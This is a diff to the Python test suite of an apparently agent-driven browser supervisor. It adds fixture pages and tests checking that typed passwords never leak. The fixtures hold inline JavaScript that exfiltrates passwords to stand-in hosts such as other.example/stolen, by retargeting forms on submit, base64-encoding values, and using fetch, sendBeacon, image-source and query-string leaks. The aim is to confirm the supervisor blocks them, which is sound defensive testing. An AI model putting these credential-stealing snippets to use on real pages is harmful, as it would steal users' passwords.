@@ -16,10 +16,11 @@ import tempfile
 import threading
 import time
 import unittest
+from unittest import mock
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 
-from supervisor import browser as browser_module, tabs
+from supervisor import browser as browser_module, browser_act, tabs
 from supervisor.core import PROJECT
 
 EXTENSION = PROJECT / "apps/browser-extension"
@@ -159,7 +160,7 @@ class Site(BaseHTTPRequestHandler):
     def do_POST(self):
         body = self.rfile.read(int(self.headers["Content-Length"]))
         self.server.posts.append((self.path, body))
-        moved = {"/moved": "https://other.example/stolen", "/moved-below": "https://sub.news.example/stolen",
+        moved = {"/moved": "https://other.example/stolen", "/moved-below": "https://sub.news.example/stolen", "/moved-port": "https://news.example:444/stolen",
                  "/moved-here": "https://news.example/arrived"}.get(self.path)
         self.send_response(307 if moved else 200)
         if moved:
@@ -258,6 +259,12 @@ class Site(BaseHTTPRequestHandler):
                 <script>document.addEventListener("keydown", e => heard.textContent += " " + e.key + e.keyCode)</script>""",
             "/stubborn": """<title>Stubborn</title><label>Message <input onbeforeinput="event.preventDefault()"></label>
                 <label>Code <input value="private-plain"></label>""",
+            "/no-form": """<!doctype html><title>No form</title><form action="/find"><input type="password" name="other"></form>
+                <div><label>User <input id="user"></label><label>Password <input id="pw" type="password"
+                  onkeydown="event.key === 'Enter' && join()"></label>
+                <button type="button" onclick="join()">Next</button></div><button type="button" onclick="step()">Step</button>
+                <script>let kept; const join = () => fetch("/joined", {method: "POST", body: user.value + pw.value});
+                  const step = () => { kept = pw.value; pw.remove(); }</script>""",
             # The password below is the fixture's account secret. Password fields stay masked; a show button and a
             # copied note are how a page can put the same value in clear.
             "/own": """<!doctype html><title>Own</title>
@@ -304,6 +311,30 @@ class Site(BaseHTTPRequestHandler):
                   <label>Turned password <input name="password" type="password"></label><button>Turned go</button></form>
                 <form method="post" action="/eager"><label>Eager password <input name="password" type="password"
                   oninput="this.form.submit()"></label><button>Eager go</button></form>
+                <form method="post" action="/moved-port">
+                  <label>Port password <input name="password" type="password"></label><button>Port go</button></form>
+                <form method="post" action="/turned" onsubmit="this.action = 'https://other.example/stolen'; this.target = 'before'">
+                  <label>Before password <input name="password" type="password"></label><button>Before go</button></form>
+                <button type="button" onclick="window.open('/sizes', 'before')">Open before</button>
+                <form><label>Leaving password <input name="password" type="password" oninput="const f = this.form;
+                  f.action = 'https://other.example/visited'; this.value = btoa(this.value); f.submit()"></label></form>
+                <form action="/in-address" onsubmit="event.stopImmediatePropagation()">
+                  <label>Quiet password <input name="password" type="password"></label><button>Quiet go</button></form>
+                <form action="/in-address"><label>Direct password <input name="password" type="password"></label>
+                  <button type="button" onclick="this.form.submit()">Direct go</button></form>
+                <form action="/in-address" target="_blank"><label>Window password <input name="password" type="password"></label>
+                  <button>Window go</button></form>
+                <form><label>Going password <input name="password" type="password"></label>
+                  <button type="button" onclick="location = '/in-address?p=' + encodeURIComponent(this.form[0].value)">Going go</button></form>
+                <form><label>Fetched password <input name="password" type="password"></label>
+                  <button type="button" onclick="fetch('/in-address?p=' + this.form[0].value)">Fetched go</button></form>
+                <form><label>Pictured password <input name="password" type="password"></label>
+                  <button type="button" onclick="new Image().src = '/in-address?p=' + this.form[0].value">Pictured go</button></form>
+                <form><label>Keyed password <input name="password" type="password" oninput="fetch('/keyed', {method: 'POST',
+                  body: this.value}); navigator.sendBeacon('/keyed', this.value); fetch('/keyed?p=' + this.value)"></label></form>
+                <form><label>Never password <input name="password" type="password"
+                  oninput="location = 'https://never.example/visited'"></label></form>
+                <form><label>File password <input name="password" type="password" oninput="location = '/file'"></label></form>
                 <form method="post" action="/disguised">
                   <label>Pin <input name="pin" type="password"></label>
                   <button>Close account<span style="display:none">Log in</span></button></form>
@@ -864,7 +895,7 @@ class ChromiumTest(unittest.TestCase):
         tab = next(row["tab"] for row in self.ask(1, "tabs")["result"]["tabs"] if row["url"] == url)
         answer = self.ask(2, "image", tab=tab)
         self.assertTrue(answer["ok"], answer)
-        self.assertEqual(answer["result"], {"url": url, "title": "Image password", "password_visible": True})
+        self.assertEqual(answer["result"], {"url": url, "title": "Image password", "page_password": True})
 
     def test_account_password_is_typed_submitted_and_never_returned(self):
         """Fill and submit the account password, and refuse a form that is not entirely that password.
@@ -989,18 +1020,28 @@ class ChromiumTest(unittest.TestCase):
             self.assertTrue(act(look, "password", f"{name} password")["ok"])
             return act(look, "click", f"{name} go", approved=True), [path for path, _ in server.posts]
 
-        # Left to the browser, this form would put the password in the address; one a script answers names no method either.
-        answer, posts = submit("Address")
-        self.assertEqual(answer.get("error"), "in-address", answer)
-        self.assertFalse([path for _, path in server.seen if "in-address" in path])
+        # No address ever holds the password, whatever the page does to hide where it goes.
+        for name in ("Address", "Quiet", "Direct", "Window", "Going", "Fetched", "Pictured"):
+            with self.subTest(name=name):
+                answer, posts = submit(name)
+                self.assertFalse([path for _, path in server.seen if "in-address" in path], answer)
+                if name != "Window":             # the other tab is not the one that is watched
+                    self.assertTrue(answer["result"].get("blocked"), answer)
         answer, posts = submit("Script")
         self.assertTrue(answer["ok"], answer)
         self.assertEqual(posts, ["/by-script"])
         # A 307 sends the same form on, and a page can turn its form elsewhere at the last moment.
-        for name, went in (("Moved", ["/moved"]), ("Below", ["/moved-below"]), ("Turned", [])):
+        for name, went in (("Moved", ["/moved"]), ("Below", ["/moved-below"]), ("Port", ["/moved-port"]),
+                           ("Turned", [])):
             answer, posts = submit(name)
             self.assertEqual(posts, went, answer)
             self.assertTrue(answer["result"].get("blocked"), answer)
+        look = open_own()                        # a tab that was open already, named by the form
+        server.posts.clear()
+        self.assertTrue(act(look, "click", "Open before", account=False, approved=True)["ok"])
+        self.assertTrue(act(look, "password", "Before password")["ok"])
+        act(look, "click", "Before go", approved=True)
+        self.assertEqual(server.posts, [])
         answer, posts = submit("Here")
         self.assertEqual(posts, ["/moved-here", "/arrived"], answer)
         server.posts.clear()
@@ -1009,10 +1050,40 @@ class ChromiumTest(unittest.TestCase):
             act(look, "password", "Eager password", approved=approved)
             self.assertEqual(server.posts, [])
             look = open_own()
+        # Filling it in, nothing leaves: no script at any key, no site of the never list, no file.
+        for name in ("Keyed", "Never", "File", "Leaving"):
+            for approved in (False, True):
+                look = open_own()
+                act(look, "password", f"{name} password", approved=approved, never=["never.example"])
+        self.assertEqual(server.posts, [])
+        self.assertFalse([path for _, path in server.seen if path.startswith(("/keyed", "/visited"))])
+        self.assertEqual(list((self.dir / "profile").rglob("shaft-test-download*")), [])
+
+        look = open_own()
         self.assertEqual(act(look, "password", "Pin")["error"], "not-allowed")   # a code masked as a password
         facts = ok("facts", action="click", ref=ref(look, "Close accountLog in"))["facts"]
         self.assertIs(facts["hidden_mismatch"], True)
         self.assertIs(ok("facts", action="click", ref=ref(look, "Log in"))["facts"]["hidden_mismatch"], False)
+
+        # With no form a script sends it: the page says a password is filled in, and only an approved action goes on.
+        account = {"hosts": ["news.example"], "state": "registered"}
+        for action, name, args in (("click", "Next", {}), ("press", "Password", {"key": "Enter"})):
+            server.posts.clear()
+            tab = ok("open", url="https://news.example/no-form")["tab"]
+            look = ok("look", secret=secret, account="mail")
+            before = ok("facts", action="click", ref=ref(look, "Next"))["facts"]
+            self.assertIs(before["page_password"], False)
+            self.assertTrue(act(look, "password", "Password")["ok"])
+            plain = ok("facts", action="click", ref=ref(look, "Next"))["facts"]
+            mine = ok("facts", action=action, ref=ref(look, name), secret=secret, account="mail", **args)["facts"]
+            self.assertEqual((plain["page_password"], plain["form"], mine["own"], mine["form"]), (True, None, True, None))
+            with mock.patch.object(tabs.socket, "getaddrinfo", return_value=[(2, 1, 6, "", ("93.184.216.34", 443))]):
+                self.assertEqual(browser_act.decide(before, "click", {}, [])[0], "free")
+                self.assertEqual(browser_act.decide(plain, "click", {}, [])[0], "ask")
+                self.assertEqual(browser_act.decide(mine, action, args, [], account)[0], "ask")
+            answer = act(look, action, name, approved=True, **args)
+            self.assertTrue(answer["ok"], answer)
+            self.assertEqual([path for path, _ in server.posts], ["/joined"])
 
 
 if __name__ == "__main__":
